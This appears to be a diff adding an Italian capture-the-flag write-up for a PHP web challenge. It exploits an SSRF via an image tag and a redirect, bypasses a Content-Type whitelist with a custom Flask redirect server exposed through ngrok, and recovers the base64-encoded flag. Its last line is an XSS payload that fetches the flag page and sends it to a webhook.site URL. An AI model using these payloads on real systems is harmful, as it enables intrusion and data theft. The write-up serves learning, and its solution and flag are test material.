@@ -1,0 +1,43 @@
+Dal source vedo che non ci sta un controllo sul redirect quindi punto a quello.
+Provo con un servizio di redirect on-the-fly come httpbin.
+
+
+[img]http://httpbin.org/redirect-to?url=http://localhost/get_flag.php[/img]         Funziona ma dato che il Content-type non è in whitelist non mi viene restituita la flag
+
+Da burpsuite vedo che mi viene detto:
+
+File type not permitted
+
+questo significa che l'attacco è andato a buon fine ma ha incontrato un intoppo, l'ultimo step per restituirmi la flag è quello di superare un controllo tramite whitelist sul tipo del file:
+
+ ['image/png', 'image/jpg', 'image/svg', 'image/gif'] sono i Content-Type concessi nell'header
+
+Questo dato si trova in $http_response_header che è una variabile automaticamente creata quando si fetcha la risorsa contenente tutti gli header riguardanti essa, in caso di redirect vengono solo aggiunti all'array gli header della destinazione finale.
+
+foreach($headers as $header){
+   if(!startsWith($header, 'Content-Type'))
+        continue;
+    $value = substr($header, strlen('Content-Type: '));
+    if(in_array($value, $whitelist)){
+        header('Content-Type: ' . $value);
+        break;
+    }else{
+        die('File type not permitted');
+    }
+
+Ogni header viene sottoposto a questo controllo, quindi vediamo che per ottenere la flag mi basta far credere al server di star ricevendo un Content-Type presente in whitelist.
+Purtroppo httpbin non ti da la possibilità di scegliere il tipo di header ritornato, quindi con flask ho creato un piccolo server sulla porta 8000 che fa un redirect a "http://localhost/get_flag.php" con l'header custom che io desidero (python3 server_redirect.py). Successivamente attivo una istanza di ngrok sulla porta 8000 (ngrok http 8000) in modo che il payload diventi:
+
+[img]https://lylah-noncondensed-elinore.ngrok-free.dev[/img]
+
+A questo punto la flag mi viene effettivamente restituita, ma il browser è fatto per stampare immagini e non testo, quindi vado sugli strumenti per sviluppatori, individuo la get e tasto destro --> "copia immagine come data URI", mi viene copiato:
+
+data:image/png;base64,Q0NJVHtQSFBfczBtZXQxbXNfMXRzX2Z1bm4xfQ==
+
+che messo su cyberchef:
+
+Q0NJVHtQSFBfczBtZXQxbXNfMXRzX2Z1bm4xfQ== --> from base64 --> CCIT{PHP_s0met1ms_1ts_funn1}
+
+Ho provato anche a sfruttare la stessa XSS1 per farmi fare pingback con la flag:
+
+<script>(async () => console.log(await (await fetch("https://webhook.site/9d6b3b85-c256-486f-a46d-edd0e5348ee7/" + await (await fetch("http://localhost/get_flag.php")).text())).json()))();</script>
